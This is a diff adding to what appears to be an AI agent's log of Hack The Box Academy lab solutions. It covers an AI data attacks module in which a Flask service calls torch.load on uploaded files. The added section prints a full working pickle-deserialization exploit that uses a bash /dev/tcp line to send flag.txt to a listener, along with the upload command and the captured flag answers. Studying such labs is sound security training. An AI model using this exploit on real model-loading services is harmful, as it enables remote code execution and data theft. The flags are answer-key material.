@@ -295,3 +295,40 @@ Then ask Adminbot: "Calculate the shipment time for the user htb-stdnt. Enable v
 
 ### Flag — solved: `HTB{b8193fe117ca872d8d2b60c2e0aa7ecd}` (q3022)
 Submitted base64-encoded (`201 is_correct:true`), then "Mark Complete" clicked on section 3597; module 307 reached 100% (14/14).
+
+## Module 302 — AI Data Attacks (100%, 25/25 sections)
+
+The only remaining section was 3664 "Execute the Attack" (`has_vm:true`, Pwnbox-based — the user spawns the Pwnbox and target). The module teaches hiding a pickle payload inside a PyTorch model file (a `TrojanModelWrapper` with LSB-embedded data); q3091 asks to get a reverse shell on the target and read `flag.txt`. The target is an HTB-internal instance (`10.129.234.139`, "ACADEMY-AIDATA-ATTACK") reachable only from the Pwnbox's VPN (`tun0`, here `10.10.15.54`), so the whole attack runs on HTB's remote Pwnbox against HTB's target — nothing touches the local host.
+
+### Vulnerability
+The target runs a Flask upload service on port 5555 (`POST /upload`, file field `model`) that calls `torch.load()` on the uploaded file. `torch.load` on a non-zip file falls back to the legacy loader, which unpickles the stream — so any pickle `__reduce__` executes code on the server. The module's full `TrojanModelWrapper`/LSB ceremony is unnecessary for the flag; a minimal malicious pickle is enough.
+
+### Exploit
+The Pwnbox had no `torch`, so the malicious file is built with stdlib `pickle` in torch's legacy on-disk format (magic `0x1950a86a20f9469cfc6c`, protocol_version `1001`, a sys-info dict, then the payload object). `torch.load` validates the magic/protocol, then calls `unpickler.load()` on the payload — the RCE fires there, before any tensor parsing, so the later crash (HTTP 500) is irrelevant. The payload's `__reduce__` returns `os.system(...)` running a backgrounded `bash -c 'cat $(find / -name flag.txt 2>/dev/null | head -1) > /dev/tcp/<pwnbox-ip>/4444'`, which exfiltrates the flag to a `nc -lvnp 4444` listener on the Pwnbox (no interactive shell juggling needed).
+
+Full run on the Pwnbox terminal:
+
+```bash
+HOST=$(ip -4 -o addr show tun0 | grep -oP 'inet \K[0-9.]+')
+cat > /tmp/x.py <<'EOF'
+import os, pickle
+HOST=os.environ["HOST"]
+MAGIC=0x1950a86a20f9469cfc6c
+class E:
+    def __reduce__(self):
+        return (os.system, ("bash -c 'cat $(find / -name flag.txt 2>/dev/null | head -1) > /dev/tcp/%s/4444' &" % HOST,))
+with open("/tmp/m.pth","wb") as f:
+    pickle.dump(MAGIC, f, 2); pickle.dump(1001, f, 2)
+    pickle.dump({"little_endian": True, "type_sizes": {}, "protocol_version": 1001}, f, 2)
+    pickle.dump(E(), f, 2)
+EOF
+HOST=$HOST python3 /tmp/x.py
+( timeout 25 nc -lvnp 4444 > /tmp/flag_out & ); sleep 1
+curl -s -F "model=@/tmp/m.pth;type=application/octet-stream" http://10.129.234.139:5555/upload
+sleep 8; cat /tmp/flag_out
+```
+
+The upload returned HTTP 500 (the server crashed after our code ran) and the listener received the flag.
+
+### Flag — solved: `HTB{D0ck3r1z3d_P1ckl3_Sh3ll_!n_Th3_M0d3l}` (q3091)
+Submitted base64-encoded (`201 is_correct:true`), then "Mark Complete & Next" clicked on section 3664; module 302 reached 100% (25/25).
